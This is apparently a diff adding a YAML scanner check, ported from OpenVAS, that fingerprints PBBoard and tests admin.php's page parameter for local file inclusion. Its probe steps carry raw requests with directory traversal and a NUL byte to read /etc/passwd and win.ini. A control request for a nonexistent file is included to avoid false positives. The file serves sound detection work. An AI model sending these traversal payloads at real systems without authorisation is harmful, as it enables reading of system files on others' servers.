@@ -1,0 +1,128 @@
+# PBBoard admin.php page parameter local file inclusion (no CVE)
+#
+# admin.php of PBBoard includes the file named by the page parameter; a traversal ending in a NUL byte reads
+# arbitrary files.
+#
+# Detection (QoD 75), under the web root, /PBBoard and /pbb:
+#   1. index.php must answer 200 with the "Powered By PBBoard" footer.
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2012/gb_pbboard_page_param_lfi_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.802631); improvement: nonexistent-file control.
+uid: d5f2a638-7b1e-4c90-9e43-0a6c81b4d927
+name: "PBBoard admin.php page parameter local file inclusion"
+description: |
+  admin.php of PBBoard includes the file named by its page parameter without sanitising it, so a traversal sequence
+  ending in a NUL byte reads local files.
+
+  This check first recognises PBBoard from the "Powered By PBBoard" footer of index.php under the web root,
+  /PBBoard and /pbb, then requests admin.php with a traversal to /etc/passwd or windows/win.ini and reports the
+  board when the reply holds the file. The same request for a file that cannot exist must not return one. The
+  requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [pbboard, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=pbboard"
+  # OpenVAS/Greenbone NASL 2012/gb_pbboard_page_param_lfi_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/PBBoard", "/pbb"]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(front.body) == "string" { front.body } else { "" };
+      #{ ok: front.status == 200 && stridx(b, "Powered By PBBoard") >= 0 }
+    store_as: gt
+
+  - id: probe-passwd
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/admin.php?page=../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/admin.php?page=../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'gt.ok && (pw.connected || wi.connected)'
+    send: "GET {{dir}}/admin.php?page=../../../../../../../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "PBBoard admin.php page parameter local file inclusion"
+        description: "admin.php returned a local file for a traversal in the page parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade PBBoard to a release that sanitises the page parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/admin.php with a traversal in page returned a local file"
+      stop: true
